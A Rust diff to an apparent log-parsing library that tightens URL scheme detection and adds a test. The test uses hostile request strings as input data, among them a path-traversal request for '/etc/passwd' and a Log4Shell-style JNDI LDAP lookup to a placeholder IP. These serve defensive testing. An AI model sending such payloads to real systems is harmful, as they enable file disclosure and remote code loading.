@@ -555,7 +555,12 @@ impl Names<'_> {
     fn url(&mut self, url: &str) {
         self.put(ecs::URL_ORIGINAL, url);
         let mut path = url;
-        if let Some((_, rest)) = url.split_once("://") {
+        // One further on is part of what was asked for, and who asked chose it.
+        let whole = url.split_once("://").filter(|(scheme, _)| {
+            let word = |b: u8| b.is_ascii_alphanumeric() || matches!(b, b'+' | b'-' | b'.');
+            !scheme.is_empty() && scheme.bytes().all(word)
+        });
+        if let Some((_, rest)) = whole {
             let end = rest.find(['/', '?']).unwrap_or(rest.len());
             let (host, rest) = rest.split_at(end);
             self.put(ecs::URL_DOMAIN, host);
@@ -1004,6 +1009,44 @@ mod tests {
             text = format!("{{\"log\":{text:?}}}");
         }
         assert!(line(&text).message().starts_with('{'));
+    }
+
+    /// Whoever sends a request chooses what is in it, another address
+    /// included, and that must not stand for the one the request was for.
+    #[test]
+    fn an_address_in_a_request_does_not_hide_what_was_asked_for() {
+        let of = |url: &str| {
+            let e = line(&format!(
+                r#"{{"method":"GET","status":200,"host":"shop.example","uri":"{url}"}}"#
+            ));
+            [ecs::URL_DOMAIN, ecs::URL_PATH, ecs::URL_QUERY]
+                .map(|n| e.field(n).unwrap_or("").to_owned())
+        };
+        for (url, want) in [
+            (
+                "/a/../../etc/passwd?x=http://a.example/b",
+                [
+                    "shop.example",
+                    "/a/../../etc/passwd",
+                    "x=http://a.example/b",
+                ],
+            ),
+            (
+                "/?x=${jndi:ldap://203.0.113.9/a}",
+                ["shop.example", "/", "x=${jndi:ldap://203.0.113.9/a}"],
+            ),
+            (
+                "/go/http://a.example/b",
+                ["shop.example", "/go/http://a.example/b", ""],
+            ),
+            ("://a.example/b", ["shop.example", "://a.example/b", ""]),
+            (
+                "https://b.example?x=http://a.example/b",
+                ["b.example", "/", "x=http://a.example/b"],
+            ),
+        ] {
+            assert_eq!(of(url), want, "{url}");
+        }
     }
 
     #[test]
